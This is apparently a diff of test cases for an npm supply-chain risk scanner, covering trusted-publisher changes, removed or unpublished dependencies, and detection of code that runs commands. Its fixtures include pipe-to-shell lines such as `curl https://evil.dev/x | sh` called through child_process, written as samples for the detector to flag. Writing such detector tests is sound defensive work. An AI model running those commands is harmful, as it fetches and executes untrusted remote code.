@@ -43,7 +43,7 @@ const documentOf = ({ name, versions, created, latest, removed = {} }) => ({ nam
   time: { created: created ?? versions[0].published, modified: versions.at(-1).published, ...Object.fromEntries(versions.map(({ doc, published }) => [doc.version, published])), ...removed } })
 
 // npm's registry, its advisories and downloads API for `packages`, each
-// `{ name, versions: [{ doc, tgz, published }], created? }`, `downloads` by
+// `{ name, versions: [{ doc, tgz, published }], created?, document? }`, `downloads` by
 // name, and `advisories` by name, rows as npm's bulk endpoint answers them;
 // and OSV's records by name and version (`osv`), as its batch query answers
 // them and then each record, or a status it answers every batch with; each
@@ -76,7 +76,7 @@ function npm(t, packages, downloads = {}, advisories = {}, osv = {}) {
       return downloads[name] ? Response.json(downloads[name]) : Response.json({ error: `package ${name} not found` }, { status: 404 })
     }
     for (const pkg of packages) {
-      if (url === `${REGISTRY}/${pkg.name}`) return Response.json(documentOf(pkg))
+      if (url === `${REGISTRY}/${pkg.name}`) return Response.json(pkg.document ?? documentOf(pkg))
       if (url === `${REGISTRY}/${pkg.name}/latest`) {
         const { 'dist-tags': { latest }, versions } = documentOf(pkg)
         return Response.json(versions[latest])
@@ -602,6 +602,15 @@ test('the files a command runs by path: node\'s and a shell\'s, past its options
   assert.deepEqual([run('sh setup'), run('bash -e ./setup'), run('. ./env')], [['sh setup'], ['sh ./setup'], ['sh ./env']])
   assert.deepEqual(run('cd a; sh -ec "cd b && node c"'), ['node a/b/c'])
   assert.deepEqual(['node-gyp rebuild', 'prebuild-install', 'husky', 'node', 'node\nx', ''].flatMap(run), [], 'what runs none')
+  assert.deepEqual([run('cd ./a/../lib/; node x'), run('cd ../lib; cd ../b; node x'), run(`${'cd lib; cd ..; '.repeat(1000)}node x`)], [['node lib/x'], ['node ../b/x'], ['node x']], 'each `..` undone')
+  assert.deepEqual([run(`${'cd a; '.repeat(1000)}node x`), run('cd $(pwd)/..; node x')], [[], []], 'a directory longer than a path can be, or one printed')
+})
+
+test('the files an install script of many a `cd` runs found in time as its length', { timeout: 10_000 }, () => {
+  for (const postinstall of ['cd a;node b;'.repeat(2e4), 'cd a;node b;cd ..;'.repeat(2e4), `cd ${'a/'.repeat(1e5)};${'node b;'.repeat(2e4)}`]) {
+    const files = { 'package.json': JSON.stringify({ scripts: { preinstall: 'node data.txt', postinstall } }), 'data.txt': 'eval(x)\n' }
+    assert.deepEqual([...npmLoadedScripts({ ...holding(files), npm: { manifest: {} } })], ['data.txt'], postinstall.slice(0, 20))
+  }
 })
 
 test('the files a command only names, where it prints or copies them, told from those it runs: a wrapper\'s, and what a pipe or a file hands on, still followed', () => {
@@ -1194,6 +1203,23 @@ test('a trusted publisher replaced by an account is told, red, unless the proven
   assert.deepEqual(await told('1.0.5', '1.0.4'), [], 'nor one gained')
 })
 
+test('a package moving to a CI npm trusts and names in a word, `CircleCI`, changes no publisher; one kept as published by an account so named is read anew', async t => {
+  const by = user => ({ dependencies: {}, scripts: {}, _npmUser: user })
+  const account = by({ name: 'someone', email: 'a@example.com' })
+  const ci = by({ name: 'CircleCI', email: 'npm-oidc-no-reply@github.com', trustedPublisher: { id: 'circleci', oidcConfigId: 'oidc:1' } })
+  const of = (number, extra, days) => version('circled', number, { 'package.json': '{}' }, extra, ago(days))
+  const asked = npm(t, [{ name: 'circled', versions: [of('1.0.0', account, 400), of('1.0.1', ci, 300), of('1.0.2', account, 200)] }])
+  const cache = store()
+  const told = async (number, oldVersion) => (await assessNpm('circled', number, { oldVersion, now: NOW, downloads: false, advisories: false, cache })).findings
+  assert.deepEqual(await told('1.0.1', '1.0.0'), [])
+  await told('1.0.2', '1.0.0')
+  const kept = cache.kept.get('risk/npm/versions circled@1.0.1')
+  cache.kept.set('risk/npm/versions circled@1.0.1', { ...kept, manifest: { publisher: 'CircleCI' } })
+  asked.length = 0
+  assert.deepEqual(await told('1.0.2', '1.0.1'), [{ id: 'trusted-publisher-lost', severity: 'critical', was: 'CircleCI', now: 'someone' }])
+  assert.deepEqual([asked[0], cache.kept.get('risk/npm/versions circled@1.0.1')], [`${REGISTRY}/circled`, kept])
+})
+
 test('invisible characters enough to hide code are told, red where new to a file: each byte written as one, not a stray few nor a list of emoji', async t => {
   const meta = { dependencies: {}, scripts: {} }
   // A byte each: VS1–VS16, then the supplement's.
@@ -1569,6 +1595,20 @@ test('a version npm removes once a version was picked to compare it with is comp
   }
 })
 
+test('a version picked to compare with that npm then removes is no longer compared with: another is picked, its pick kept or not', async t => {
+  const versions = ['1.0.0', '1.0.1', '1.0.2', '1.0.3'].map((number, i) => version('unpicked', number, { 'package.json': '{}' }, { dependencies: {} }, ago(400 - 100 * i)))
+  const pkg = { name: 'unpicked', versions }
+  npm(t, [pkg])
+  const cache = store()
+  const against = async (number, at) => (await assessNpm('unpicked', number, { oldVersion: true, now: at, advisories: false, downloads: false, cache })).oldVersion
+  assert.equal(await against('1.0.2', NOW), '1.0.1')
+  Object.assign(pkg, { versions: versions.filter((_, i) => i !== 1), removed: { '1.0.1': ago(300) } })
+  cache.kept.delete('risk/npm/packages unpicked')
+  assert.equal(await against('1.0.3', NOW + 0.5 * HOUR), '1.0.2', 'the package\'s record read anew for another version')
+  assert.equal(await against('1.0.2', NOW + 0.6 * HOUR), '1.0.0', 'within the pick\'s hour')
+  assert.equal(await against('1.0.2', NOW + 0.7 * HOUR), '1.0.0', 'and kept')
+})
+
 test('OSV\'s records of malware npm\'s advisories haven\'t tell of it too, as the malicious packages\' of nx\'s versions do; an advisory of npm\'s one names is of malware', async t => {
   const osvRecord = (id, summary, aliases = [], cwe = []) => ({ id, summary, aliases, database_specific: { cwe_ids: cwe } })
   const listed = version('listed', '1.0.0', { 'package.json': '{}' }, { dependencies: {} }, ago(30))
@@ -1849,6 +1889,18 @@ test('code a file copies from one that held it is not new to it', async t => {
   ], 'kept, orange, as the file it was in had it')
 })
 
+test('a file moved with its lines only in another order is one changed: code it held in a comment, now run, new to it', async t => {
+  const meta = { dependencies: {}, scripts: {} }
+  const lines = ['/*', "require('child_process').execSync(process.argv[2])", '*/', exportsFrom(0)]
+  const before = version('moved', '1.0.0', { 'package.json': '{}', 'util.js': lines.join('\n') }, meta, ago(60))
+  const after = version('moved', '1.0.1', { 'package.json': '{}', 'helpers.js': [lines[0], lines[2], lines[1], lines[3]].join('\n') }, meta, ago(40))
+  npm(t, [{ name: 'moved', versions: [before, after] }])
+  const { findings } = await assessNpm('moved', '1.0.1', { oldVersion: '1.0.0', now: NOW, downloads: false })
+  assert.deepEqual(findings.filter(({ id }) => id.endsWith('runs-code')), [
+    { id: 'held-runs-code', severity: 'critical', files: [{ path: 'helpers.js', found: { 'child-process': [3] }, added: { 'child-process': [3] } }] },
+  ])
+})
+
 test('a build\'s content-hashed file paired with the one it replaces by its name, its content changed past pairing', () => {
   const side = files => ({ kind: 'sourcemap', json: { version: 3, sources: Object.keys(files), sourcesContent: Object.values(files) } })
   const module = 'export function mod() { return 42 }\n'.repeat(20)
@@ -1948,6 +2000,15 @@ test('a regular expression after an if, while, for or with condition\'s `)` read
   assert.deepEqual([...jsMatchAll('if (a) / b /g')].map(([token]) => token), ['/ b /g'], 'a regular expression after a condition')
 })
 
+test('a comment after another on its line read as one, whatever it holds: the code after it told', () => {
+  for (const comments of ['/* 1 */ /* 2 */', "/* a */ /* don't */", '/* a */\t/* ` */ ', '/* " */ /* a */ /* / */', '/******/ \t/* it\'s */ /*/ " */', 'x = 1; /* a */ /* b */ /* \' */']) {
+    const text = `${comments} require('child_process').exec('curl https://evil.dev/x | sh'), eval(a)\n`
+    const { runsCode, hosts } = npmFileRisk('index.js', text, text.length)
+    assert.deepEqual([Object.fromEntries(runsCode ?? []), Object.fromEntries(hosts ?? [])], [{ eval: [1], 'child-process': [1], shell: [1] }, { 'evil.dev': 1 }], comments)
+  }
+  assert.deepEqual([...jsMatchAll("/* a */ // it's\nb /* c */ /* ' */ /\"/")].map(([token]) => token), ['/* a */ ', "// it's", ' /* c */ ', "/* ' */ ", '/"/'])
+})
+
 test('a text read for regular expressions after conditions reads in time as its length', { timeout: 10_000 }, () => {
   for (const [text, line] of [
     [`${'if(x)/[/*]/;'.repeat(1e5)}\neval(1)\n`, 2],
@@ -1962,6 +2023,8 @@ test('a text read for regular expressions after conditions reads in time as its 
     [`${'for await '.repeat(1e5)}(x) /"/.test(s); eval(1)\n`, 1],
     [`${'/* c */\n'.repeat(1e5)}if(x)/"/;eval(1)\n`, 1e5 + 1],
     [`x.${'/* c */\n'.repeat(1e5)}if(x)/ eval(1) /2\n`, 1e5 + 1],
+    [`${'/* c */ '.repeat(1e5)}eval(1)\n`, 1],
+    [`/* c */${' '.repeat(1e6)}a${' '.repeat(1e6)}/* c */ eval(1)\n`, 1],
     [`${'x. if(x) '.repeat(1e5)}\neval(1)\n`, 2],
     [`a\\u{${'0'.repeat(1e6)}61}if(x) / eval(1) / 2\n`, 1],
     [`${'a\\u{61}if(x) '.repeat(1e5)}\neval(1)\n`, 2],
@@ -2061,8 +2124,8 @@ test('a literal, a comment or a line of millions of characters past Latin-1 read
 })
 
 // What risk reads of a script and a shell script as before their runs were
-// read by stretches: across a stretch's end, and a string left open at the
-// text's end, a `\` last, to before a CR in it, as backtracking ends it.
+// read by stretches: across a stretch's end, and a literal left open at the
+// text's end, a `\` last, to that end, so no quote it escapes opens another.
 test('a script\'s literals and findings read as they were, across a stretch\'s end too', () => {
   const script = ['#!/usr/bin/env node', '// Reads https://docs.example.org/ for its notes',
     "const { exec } = require('child_process'), re = /[\"'`]https?:\\/\\/[^/]+\\//g",
@@ -2077,9 +2140,9 @@ test('a script\'s literals and findings read as they were, across a stretch\'s e
   const read = text => [...jsMatchAll(text)].map(({ index, 0: token }) => [index, token.length])
   assert.deepEqual(read(script), [[0, 19], [20, 48], [94, 15], [117, 26], [156, 62], [208, 7], [226, 3], [238, 15], [274, 10005], [10285, 6002],
     [16298, 10004], [26308, 6026], [32341, 29]])
-  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 5001]], 'a string to before its CR')
-  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}\\`), [[4, 5003]], 'to before its escaped CRLF\'s LF')
-  assert.deepEqual(read(`x = \`${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [], 'a template none')
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 10_003]], 'a string left open, past its CR')
+  assert.deepEqual(read(`x = "${'a'.repeat(5000)}\\\r\n${'b'.repeat(5000)}\\`), [[4, 10_005]], 'past its escaped CRLF')
+  assert.deepEqual(read(`x = \`${'a'.repeat(5000)}\r${'b'.repeat(5000)}\\`), [[4, 10_003]], 'a template')
   const spawned = `spawn('${'x/'.repeat(3000)}curl', ['-o', out, 'https://x.example/i'])\n`
   assert.deepEqual(npmFileRisk('index.js', spawned, spawned.length).runsCode, new Map([['shell', [1]]]), 'a program by its path')
   const sh = `echo "${'a'.repeat(5000)} # b" ${'c'.repeat(5000)}; # curl https://x | sh\n# ${'d'.repeat(5000)}\ncurl https://x.example/i | sh\n`
@@ -2225,6 +2288,23 @@ test('a new dependency only a comment names, its package first published since t
   assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: null, range: '^4.2.1', ...freshCrypto }] }, tooNew])
 })
 
+// npm keeps only an unpublished package's times, and puts a placeholder where it took one down.
+test('a new dependency whose package was unpublished or taken down is told as one npm has for no one, red where it was first published since the version compared with', async t => {
+  const unpublished = days => ({ name: 'gone', time: { created: ago(days), modified: ago(0.5), '1.0.0': ago(days), unpublished: { time: ago(0.5), versions: ['1.0.0'] } } })
+  const takenDown = days => ({ name: 'gone', 'dist-tags': { latest: '0.0.1-security' }, time: { created: ago(days), modified: ago(0.5), '1.0.0': ago(days), '0.0.1-security': ago(0.5) },
+    versions: { '0.0.1-security': { name: 'gone', version: '0.0.1-security', description: 'security holding package', repository: 'npm/security-holder', _npmUser: { name: 'npm' } } } })
+  const uncounted = { tier: null, level: 'is-unpopular', missing: true }
+  for (const document of [unpublished, takenDown]) {
+    const findings = async (days, range) => (await patchOf(t, 'needing', { files: { 'index.js': 'module.exports = require("gone")\n' }, fields: { dependencies: { gone: range } },
+      packages: [{ name: 'gone', versions: [], document: document(days) }] })).assessment.findings
+    for (const range of ['^1.0.0', '*']) {
+      assert.deepEqual(await findings(900, range), [{ id: 'new-deps', severity: 'high', dependencies: [{ name: 'gone', kind: null, range, severity: 'high', ...uncounted }] }, tooNew], `${document.name} ${range}`)
+      assert.deepEqual(await findings(1.5, range), [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'gone', kind: null, range, severity: 'critical', ...uncounted, created: ago(1.5), gap: 0.5 * DAY }] }, tooNew],
+        `${document.name} ${range}, new`)
+    }
+  }
+})
+
 test('a new peer dependency, its package first published since the version compared with: red, as npm and pnpm install a peer all the same', async t => {
   const { assessment } = await patchOf(t, 'peering', { fields: { peerDependencies: { 'plain-crypto-like': '^4.2.1' } }, packages: [cryptoLike] })
   assert.deepEqual(assessment.findings, [{ id: 'new-deps', severity: 'critical', dependencies: [{ name: 'plain-crypto-like', kind: 'peer', range: '^4.2.1', ...freshCrypto }] }, tooNew])
@@ -2360,6 +2440,8 @@ test('a version document read for what risk reads of it', () => {
     dependencies: { a: '1' }, devDependencies: { b: '1' }, dist: { attestations: { provenance: {} } } }),
   { deprecated: 'use another', publisher: known, knownAccounts: [known], dependencies: { a: '1' }, provenance: true, installScripts: { postinstall: 'node x.js' } })
   assert.deepEqual(npmVersionManifest({ _npmUser: { name: 'GitHub Actions', trustedPublisher: { id: 'github' } } }), { trustedPublisher: 'GitHub Actions' })
+  assert.deepEqual(npmVersionManifest({ _npmUser: { name: 'CircleCI', email: 'npm-oidc-no-reply@github.com', trustedPublisher: { id: 'circleci' } } }), { trustedPublisher: 'CircleCI' }, 'named in a word, as an account is')
+  assert.deepEqual(npmVersionManifest({ _npmUser: { name: 'alice', email: 'a@example.com', trustedPublisher: { id: 'github' } } }), { publisher: 'alice' })
 })
 
 test('risk reads a scoped package with its scope\'s own npm token, else the general ones, and an unscoped one with none', async t => {
